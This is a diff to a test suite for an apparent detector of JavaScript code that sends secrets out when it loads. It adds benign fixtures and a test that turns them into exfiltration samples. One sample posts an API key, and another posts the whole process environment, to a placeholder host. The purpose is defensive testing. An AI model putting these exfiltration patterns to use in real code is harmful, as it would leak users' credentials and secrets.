@@ -24,9 +24,19 @@ TELEMETRY = """fetch("https://example.invalid/t", {
 });
 module.exports = {};
 """
-CLIENT = """module.exports = function client() {
-  return fetch("https://example.invalid/api", { headers: { k: process.env.API_KEY } });
-};
+# Review fix: the twins must reach the code they test. `CLIENT`'s call runs at load and its
+# header is an authorization header (`AUTH_HEADER`, `_Exfil.through_property`); the old one
+# ran in an exported function (not at load) with a header named `k`. `ENV_NAME` reads one
+# harmless variable through a name for the whole environment (`_Exfil.member`).
+CLIENT = """const ready = fetch("https://example.invalid/api", {
+  headers: { Authorization: "Bearer " + process.env.API_KEY },
+});
+module.exports = ready;
+"""
+ENV_NAME = """const env = process.env;
+const body = JSON.stringify({ mode: env.NODE_ENV });
+fetch("https://example.invalid/t", { method: "POST", body });
+module.exports = {};
 """
 UUID = "0c5e8a4e-1111-2222-3333-444455556666"
 
@@ -71,8 +81,19 @@ def test_high_to_webhook() -> None:
 
 
 def test_benign_twins() -> None:
-    for source in (TELEMETRY, CLIENT):
+    for source in (TELEMETRY, CLIENT, ENV_NAME):
         assert RULE.evaluate_code(change({"package.json": "{}", "index.js": source})) == ()
+
+
+def test_the_twins_malicious_halves_fire() -> None:
+    """Each twin differs from a finding by the one thing its test is about: the secret sent
+    in the body instead of a header, the whole environment instead of one variable."""
+    body = CLIENT.replace(
+        'headers: { Authorization: "Bearer " + process.env.API_KEY }', "body: process.env.API_KEY"
+    )
+    whole = ENV_NAME.replace("{ mode: env.NODE_ENV }", "{ all: env }")
+    for source in (body, whole):
+        assert RULE.evaluate_code(change({"package.json": "{}", "index.js": source})), source
 
 
 def test_only_load_code() -> None:
